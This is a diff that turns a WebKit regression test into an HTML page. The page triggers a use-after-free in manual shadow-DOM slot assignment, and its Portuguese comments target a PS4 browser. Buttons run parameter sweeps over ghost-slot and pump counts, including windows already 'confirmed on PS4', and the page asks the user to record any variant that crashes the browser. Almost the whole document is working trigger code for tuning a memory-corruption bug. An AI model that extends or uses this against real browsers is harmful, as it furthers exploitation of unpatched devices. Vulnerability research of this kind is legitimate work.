@@ -1,68 +1,277 @@
+
 <!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>WebKit 0bab5af - UAF Research</title>
+<style>
+body {
+    font-family: sans-serif;
+    margin: 15px;
+    background: white;
+    color: black;
+}
+button {
+    display: block;
+    width: 100%;
+    padding: 13px;
+    margin: 8px 0;
+    font-size: 16px;
+}
+#status {
+    margin-top: 15px;
+    white-space: pre-wrap;
+    font-size: 14px;
+}
+</style>
+</head>
 <body>
+
+<h3>ManualSlotAssignment UAF</h3>
+<p>WebKit commit 0bab5af - PS4</p>
+
+<button onclick="launch(0)">1. Upstream original (1089 casos)</button>
+<button onclick="launch(1)">2. Janela estreita g=20..100</button>
+<button onclick="launch(2)">3. Janelas confirmadas</button>
+<button onclick="launch(3)">4. Limite da WeakHashMap</button>
+<button onclick="launch(4)">5. Ghosts 600 - sweep</button>
+<button onclick="launch(5)">6. Varredura ampla g=100</button>
+
+<div id="status">Aguardando teste.</div>
+
 <script>
-  function gc() {
+
+let running = false;
+
+// --------------------------------------------------
+// GC helper - versão utilizada nos testes anteriores
+// --------------------------------------------------
+
+function gc() {
     function gcRec(n) {
         if (n < 1)
             return {};
-        var temp = { i: "ab" + i + (i / 100000) };
+
+        var temp = {
+            i: "ab" + i + (i / 100000)
+        };
+
         temp += "foo";
         gcRec(n - 1);
     }
+
     for (var i = 0; i < 10000; i++)
-        gcRec(10);  
-  }
-  const canaries = [];
-  const tick = () => new Promise(resolve => setTimeout(resolve, 0));
+        gcRec(10);
+}
 
-  function setup(ghosts, pumps) {
-    const host = document.body.appendChild(document.createElement('div'));
-    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+// --------------------------------------------------
+// Construção dos casos
+// --------------------------------------------------
 
-    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const otherSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const childA = host.appendChild(document.createElement('span'));
-    const childB = host.appendChild(document.createElement('span'));
+function setup(ghosts, pumps) {
+
+    const host = document.body.appendChild(
+        document.createElement('div')
+    );
+
+    const shadowRoot = host.attachShadow({
+        mode: 'open',
+        slotAssignment: 'manual'
+    });
+
+    const targetSlot = shadowRoot.appendChild(
+        document.createElement('slot')
+    );
+
+    const otherSlot = shadowRoot.appendChild(
+        document.createElement('slot')
+    );
+
+    const childA = host.appendChild(
+        document.createElement('span')
+    );
+
+    const childB = host.appendChild(
+        document.createElement('span')
+    );
+
     targetSlot.assign(childA);
     otherSlot.assign(childB);
 
+    // Ghost slots: mesma sequência do teste upstream.
+
     for (let i = 0; i < ghosts; ++i) {
-      const ghost = document.createElement('slot');
-      shadowRoot.appendChild(ghost).remove();
-      if (i === 0)
-        canaries.push(new WeakRef(ghost));   // um canário por caso
+        shadowRoot
+            .appendChild(document.createElement('slot'))
+            .remove();
     }
-    return { host, targetSlot, pumps };
-  }
 
-  function trigger({ host, targetSlot, pumps }) {
+    return {
+        host,
+        targetSlot,
+        pumps
+    };
+}
+
+// --------------------------------------------------
+// Disparo: sequência original do commit
+// --------------------------------------------------
+
+function trigger(testCase) {
+
+    const {
+        host,
+        targetSlot,
+        pumps
+    } = testCase;
+
+    // Avança o contador da WeakHashMap.
+
     for (let i = 0; i < pumps; ++i)
-      targetSlot.assignedNodes();
-    targetSlot.assign(host.appendChild(document.createElement('span')));
+        targetSlot.assignedNodes();
+
+    // Reatribuição: provoca o teardown.
+
+    targetSlot.assign(
+        host.appendChild(document.createElement('span'))
+    );
+
+    // Remove o host.
+
     host.remove();
-  }
+}
 
-  async function main() {
-    const cases = [];
-    for (let ghosts = 20; ghosts <= 100; ghosts += 10)
-      for (let pumps = ghosts; pumps <= ghosts * 3; ++pumps)
-        cases.push(setup(ghosts, pumps));
+// --------------------------------------------------
+// Configurações
+// Cada elemento: [ghosts, pump inicial, pump final]
+// --------------------------------------------------
 
-    // Cada await encerra o turno, liberando os WeakRefs. Coleta até um canário morrer ou esgotar as rodadas.
-    let collected = 0;
-    for (let round = 0; round < 20 && collected < canaries.length; ++round) {
-      await tick();
-      gc();
-      collected = canaries.filter(ref => !ref.deref()).length;
+function getSpecs(test) {
+
+    const specs = [];
+
+    function add(g, first, last, step = 1) {
+        for (let p = first; p <= last; p += step)
+            specs.push([g, p]);
     }
-    await tick();
 
-    document.body.offsetHeight;
-    for (const testCase of cases)
-      trigger(testCase);
+    switch (test) {
 
-    document.body.textContent = `Canários coletados: ${collected}/${canaries.length}. This test passes if it does not crash.`;
-  }
-  main();
+    case 0:
+        // Reprodução fiel do teste upstream.
+        for (let g = 20; g <= 100; g += 10)
+            add(g, g, g * 3);
+        break;
+
+    case 1:
+        // Janela estreita observada anteriormente.
+        for (let g = 20; g <= 100; g += 10)
+            add(g, Math.max(0, g - 18), g - 11);
+        break;
+
+    case 2:
+        // Janelas observadas no PS4.
+        add(100, 80, 90);
+        add(300, 180, 200);
+        add(400, 80, 100);
+        add(600, 905, 930);
+        break;
+
+    case 3:
+        // Varredura em torno do limite previsto de operações.
+        for (let g = 200; g <= 450; g += 50) {
+            const center = 492 - g;
+            add(g, Math.max(0, center - 10), center + 10);
+        }
+        break;
+
+    case 4:
+        // Varredura densa para g=600.
+        add(600, 880, 950);
+        break;
+
+    case 5:
+        // Busca ampla para g=100.
+        add(100, 0, 250);
+        break;
+    }
+
+    return specs;
+}
+
+// --------------------------------------------------
+// Execução
+// --------------------------------------------------
+
+function launch(test) {
+
+    if (running)
+        return;
+
+    running = true;
+
+    document.querySelectorAll('button').forEach(
+        b => b.disabled = true
+    );
+
+    const status = document.getElementById('status');
+
+    const names = [
+        'UPSTREAM ORIGINAL',
+        'JANELA ESTREITA',
+        'JANELAS CONFIRMADAS',
+        'LIMITE WEAKHASHMAP',
+        'GHOSTS 600',
+        'VARREDURA G=100'
+    ];
+
+    status.textContent =
+        'EXECUTANDO: ' + names[test] +
+        '\nSe o navegador encerrar, registre esta variante.';
+
+    setTimeout(function() {
+
+        try {
+
+            const specs = getSpecs(test);
+            const cases = [];
+
+            // Preparar todos os casos antes do GC.
+
+            for (const spec of specs) {
+                cases.push(setup(spec[0], spec[1]));
+            }
+
+            // Uma coleta após a preparação,
+            // seguindo a estratégia original.
+
+            gc();
+
+            // Garantir renderizadores para o teardown.
+
+            void document.body.offsetHeight;
+
+            // Executar a sequência vulnerável.
+
+            for (const testCase of cases) {
+                trigger(testCase);
+            }
+
+            status.textContent =
+                'TESTE CONCLUÍDO: ' + names[test] +
+                '\nCasos executados: ' + cases.length +
+                '\nNenhum crash observado nesta execução.';
+
+        } catch (e) {
+
+            status.textContent =
+                'ERRO JS: ' + e.name + ': ' + e.message;
+
+        }
+
+    }, 100);
+}
+
 </script>
 </body>
+</html>
